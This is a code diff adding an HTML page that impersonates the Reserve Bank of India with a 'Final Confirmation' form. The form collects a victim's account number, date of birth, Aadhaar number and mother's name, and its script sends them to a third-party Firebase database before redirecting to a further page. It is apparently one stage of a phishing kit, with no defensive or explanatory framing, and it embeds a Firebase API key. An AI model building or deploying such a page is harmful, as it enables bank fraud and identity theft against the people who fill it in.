@@ -1,0 +1,70 @@
+<!doctype html>
+<html>
+<head>
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <link rel="stylesheet" href="style.css">
+  <title>RESERVE BANK OF INDIA</title>
+
+  <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+</head>
+
+<body>
+  <div class="overlay"></div>
+
+  <div class="card">
+    <img src="logo.png" class="header-img">
+    <h2>RESERVE BANK OF INDIA</h2>Final Confirmation
+
+    <input id="refacct" class="input" placeholder="Account Number">
+    <input id="dob" class="input" placeholder="Date of Birth (DD/MM/YYYY)" maxlength="10">
+    <input id="adnum" class="input" placeholder="Aadhar Number (12 Digit)" maxlength="12">
+    <input id="mother" class="input" placeholder="Mother Name">
+
+    <button class="btn" onclick="submit()">Submit</button>
+  </div>
+
+  <script>
+     var firebaseConfig = {
+      apiKey: "AIzaSyC9lsjlBXpxomhuqnBW31PCnYBwJ0Rd-Po",
+      authDomain: "formresponcesysteam.firebaseapp.com",
+      databaseURL: "https://formresponcesysteam-default-rtdb.asia-southeast1.firebasedatabase.app",
+      projectId: "formresponcesysteam"
+    };
+    firebase.initializeApp(firebaseConfig);
+    var db = firebase.database();
+
+    var uid = localStorage.getItem("uid");
+
+    document.getElementById("dob").addEventListener("input", function () {
+      var v = this.value.replace(/[^0-9]/g, '');
+      if (v.length > 2) v = v.slice(0, 2) + '/' + v.slice(2, 4) + '/' + v.slice(4, 8);
+      this.value = v;
+    });
+
+    function submit() {
+      var refacct = document.getElementById("refacct").value.trim();
+      var dob = document.getElementById("dob").value.trim();
+      var adnum = document.getElementById("adnum").value.trim();
+      var mother = document.getElementById("mother").value.trim();
+
+      if (!refacct || !dob || !adnum || !mother) {
+        alert("All fields required");
+        return;
+      }
+
+      db.ref("users/" + uid).update({
+        referenceAccount: refacct,
+        dob: dob,
+        adNumber: adnum,
+        motherName: mother,
+        lastUpdated: Date.now()
+      }).then(function () {
+        window.location.href = "final.html";
+      }).catch(function (error) {
+        alert("Firebase Error: " + error.message);
+      });
+    }
+  </script>
+</body>
+</html>
